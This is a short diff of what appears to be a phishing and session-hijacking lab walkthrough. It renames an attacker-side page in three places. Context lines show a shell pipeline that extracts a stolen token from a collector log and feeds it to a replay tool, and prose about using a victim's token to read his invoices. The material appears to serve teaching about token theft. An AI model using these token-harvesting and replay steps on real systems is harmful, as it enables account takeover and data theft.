@@ -51,7 +51,7 @@ grep -o 't=[^ ]*' ~/collector.log | tail -1 | cut -c3- | /opt/tools/use-cookie.p
 ```
 
 ```attacker-web
-phish/use-cookie
+phish/use-cookie-token-in-localstorage
 ```
 
 The portal's **Try it** console holds Erik's token, decoded beside the field: `"sub": "erik.lund"`. Press **Get
@@ -80,7 +80,7 @@ grep -o 't=[^ ]*' ~/collector.log | tail -1 | cut -c3- | /opt/tools/use-cookie.p
 ```
 
 ```attacker-web
-phish/use-cookie
+phish/use-cookie-token-in-localstorage
 ```
 
 Press **Get invoices**: Erik's invoices again. The token was only in a different drawer.
@@ -100,7 +100,7 @@ grep -o 't=[^ ]*' ~/collector.log | tail -1 | cut -c3- | /opt/tools/use-cookie.p
 ```
 
 ```attacker-web
-phish/use-cookie
+phish/use-cookie-token-in-localstorage
 ```
 
 The console's field holds the word `undefined`, and says `Not a JSON Web Token`. **Get invoices** answers
